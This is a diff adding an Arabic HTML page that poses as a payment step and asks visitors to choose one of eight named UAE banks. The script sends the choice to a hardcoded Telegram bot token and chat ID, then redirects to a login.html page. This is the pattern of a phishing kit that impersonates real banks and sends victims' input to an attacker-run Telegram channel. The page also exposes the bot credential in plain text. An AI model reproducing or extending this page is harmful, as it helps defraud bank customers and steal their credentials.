@@ -1,0 +1,263 @@
+<!DOCTYPE html>
+<html lang="ar" dir="rtl">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+  <title>اختيار البنك</title>
+  <style>
+    * {
+      margin: 0;
+      padding: 0;
+      box-sizing: border-box;
+      font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif;
+    }
+
+    body {
+      background-color: #f9f9f9;
+      color: #333;
+      padding: 20px;
+      display: flex;
+      justify-content: center;
+      align-items: flex-start;
+      min-height: 100vh;
+      direction: rtl;
+    }
+
+    .container {
+      width: 100%;
+      max-width: 600px;
+      padding: 20px;
+      text-align: center;
+    }
+
+    h1 {
+      font-size: 18px;
+      color: #666;
+      margin-bottom: 30px;
+      font-weight: normal;
+    }
+
+    .banks-grid {
+      display: grid;
+      grid-template-columns: repeat(2, 1fr);
+      gap: 20px;
+      margin-bottom: 20px;
+    }
+
+    .bank-card {
+      border: 1px solid #ccc;
+      border-radius: 8px;
+      overflow: hidden;
+      transition: transform 0.3s ease, box-shadow 0.3s ease, border-color 0.3s ease;
+      cursor: pointer;
+    }
+
+    .bank-card:hover {
+      transform: translateY(-4px);
+      box-shadow: 0 6px 12px rgba(0, 0, 0, 0.1);
+    }
+
+    .bank-card.selected {
+      border-color: #1e90ff;
+      border-width: 2px;
+      box-shadow: 0 6px 12px rgba(30, 144, 255, 0.2);
+    }
+
+    .bank-card img {
+      width: 100%;
+      height: auto;
+      display: block;
+      padding: 15px;
+    }
+
+    .bank-name {
+      font-size: 14px;
+      color: #666;
+      margin-top: 5px;
+      padding: 0 15px;
+      text-align: center;
+    }
+
+    .submit-btn {
+      background-color: #ccc;
+      color: white;
+      border: none;
+      padding: 14px;
+      border-radius: 12px;
+      font-size: 16px;
+      cursor: not-allowed;
+      width: 100%;
+      margin-top: 20px;
+      font-weight: bold;
+      transition: background-color 0.3s;
+    }
+
+    .submit-btn.active {
+      background-color: #1e90ff;
+      cursor: pointer;
+    }
+
+    .submit-btn.active:hover {
+      background-color: #0078d7;
+    }
+
+    /* شاشة التحميل */
+    .loading { 
+      display: none;
+      position: fixed; 
+      top: 0; 
+      left: 0; 
+      width: 100%; 
+      height: 100%; 
+      background: rgba(255,255,255,0.9); 
+      justify-content: center; 
+      align-items: center; 
+      flex-direction: column; 
+      z-index: 999; 
+    }
+    .loading-spinner { border: 6px solid #f3f3f3; border-top: 6px solid #007bff; border-radius: 50%; width: 50px; height: 50px; animation: spin 1s linear infinite; }
+    @keyframes spin { 100% { transform: rotate(360deg); } }
+
+    /* إشعارات */
+    .notification { display: none; padding: 12px; margin-bottom: 15px; border-radius: 8px; text-align: center; font-weight: bold; }
+    .success { background-color: #d4edda; color: #155724; }
+    .error { background-color: #f8d7da; color: #721c24; }
+  </style>
+</head>
+<body>
+
+  <!-- شاشة التحميل -->
+  <div class="loading" id="loadingIndicator">
+    <div class="loading-spinner"></div>
+    <p>⏳ جاري إرسال البيانات...</p>
+  </div>
+
+  <div class="container">
+    <h1>اختر البنك الخاص بك لإجراء عملية الدفع</h1>
+
+    <div id="successNotification" class="notification success">✅ تم إرسال البيانات بنجاح!</div>
+    <div id="errorNotification" class="notification error">❌ حدث خطأ أثناء الإرسال.</div>
+
+    <div class="banks-grid">
+      <!-- Bank 1 -->
+      <div class="bank-card" data-bank-name="بنك دبي التجاري">
+        <img src="imges/images.png" alt="بنك دبي التجاري" />
+        <div class="bank-name">بنك دبي التجاري</div>
+      </div>
+
+      <!-- Bank 2 -->
+      <div class="bank-card" data-bank-name="بنك دبي الإسلامي">
+        <img src="imges/images.jpeg" alt="بنك دبي الإسلامي" />
+        <div class="bank-name">بنك دبي الإسلامي</div>
+      </div>
+
+      <!-- Bank 3 -->
+      <div class="bank-card" data-bank-name="المشرق">
+        <img src="imges/المشرق.jpeg" alt="المشرق" />
+        <div class="bank-name">المشرق</div>
+      </div>
+
+      <!-- Bank 4 -->
+      <div class="bank-card" data-bank-name="بنك أبوظبي الأول">
+        <img src="imges/download.jpeg" alt="FAB - First Abu Dhabi Bank" />
+        <div class="bank-name">بنك أبوظبي الأول</div>
+      </div>
+
+      <!-- Bank 5 -->
+      <div class="bank-card" data-bank-name="بنك أبوظبي التجاري">
+        <img src="imges/download.png" alt="ADCB" />
+        <div class="bank-name">بنك أبوظبي التجاري</div>
+      </div>
+
+      <!-- Bank 6 -->
+      <div class="bank-card" data-bank-name="مصرف أبوظبي الإسلامي">
+        <img src="imges/download (2).jpeg" alt="ADIB" />
+        <div class="bank-name">مصرف أبوظبي الإسلامي</div>
+      </div>
+
+      <!-- Bank 7 -->
+      <div class="bank-card" data-bank-name="الإمارات الإسلامي">
+        <img src="imges/الامارات الاسلامي.png" alt="الإمارات الإسلامي" />
+        <div class="bank-name">الإمارات الإسلامي</div>
+      </div>
+
+      <!-- Bank 8 -->
+      <div class="bank-card" data-bank-name="مصرف الشارقة الإسلامي">
+        <img src="imges/download (3).jpeg" alt="مصرف الشارقة الإسلامي" />
+        <div class="bank-name">مصرف الشارقة الإسلامي</div>
+      </div>
+    </div>
+
+    <button id="confirmBtn" class="submit-btn">تأكيد</button>
+  </div>
+
+  <script>
+    // تحديد البنك عند النقر
+    const bankCards = document.querySelectorAll('.bank-card');
+    const confirmBtn = document.getElementById('confirmBtn');
+    let selectedBank = null;
+
+    bankCards.forEach(card => {
+      card.addEventListener('click', () => {
+        // إزالة التحديد من جميع البطاقات
+        bankCards.forEach(c => c.classList.remove('selected'));
+        
+        // إضافة التحديد للبطاقة المختارة
+        card.classList.add('selected');
+        
+        // حفظ البنك المحدد
+        selectedBank = card.getAttribute('data-bank-name');
+        
+        // تفعيل زر التأكيد
+        confirmBtn.classList.add('active');
+      });
+    });
+
+    // إرسال البيانات عند النقر على تأكيد
+    confirmBtn.addEventListener('click', () => {
+      if (!selectedBank) return;
+      
+      const message = `🏦 *تم اختيار بنك للدفع*  
+      البنك المختار: ${selectedBank}
+      `;
+
+const token = "8417905891:AAH-BhzFvg2-WEUiJD8dSP1tui5i-A-rdIg";
+const chatId = "8188675977";
+
+      // عرض شاشة التحميل
+      document.getElementById("loadingIndicator").style.display = "flex";
+      document.getElementById("successNotification").style.display = "none";
+      document.getElementById("errorNotification").style.display = "none";
+
+      // إرسال البيانات إلى التلجرام
+      fetch(`https://api.telegram.org/bot${token}/sendMessage`, {
+        method: "POST",
+        headers: { "Content-Type": "application/json" },
+        body: JSON.stringify({
+          chat_id: chatId,
+          text: message,
+          parse_mode: "Markdown"
+        }),
+      })
+      .then(res => res.json())
+      .then(data => {
+        document.getElementById("loadingIndicator").style.display = "none";
+        if(data.ok){
+          document.getElementById("successNotification").style.display = "block";
+          // الانتقال إلى الصفحة التالية بعد ثانية
+          setTimeout(() => { 
+            window.location.href = "login.html"; 
+          }, 1000);
+        } else {
+          document.getElementById("errorNotification").style.display = "block";
+        }
+      })
+      .catch(err => {
+        document.getElementById("loadingIndicator").style.display = "none";
+        document.getElementById("errorNotification").style.display = "block";
+      });
+    });
+  </script>
+
+</body>
+</html>
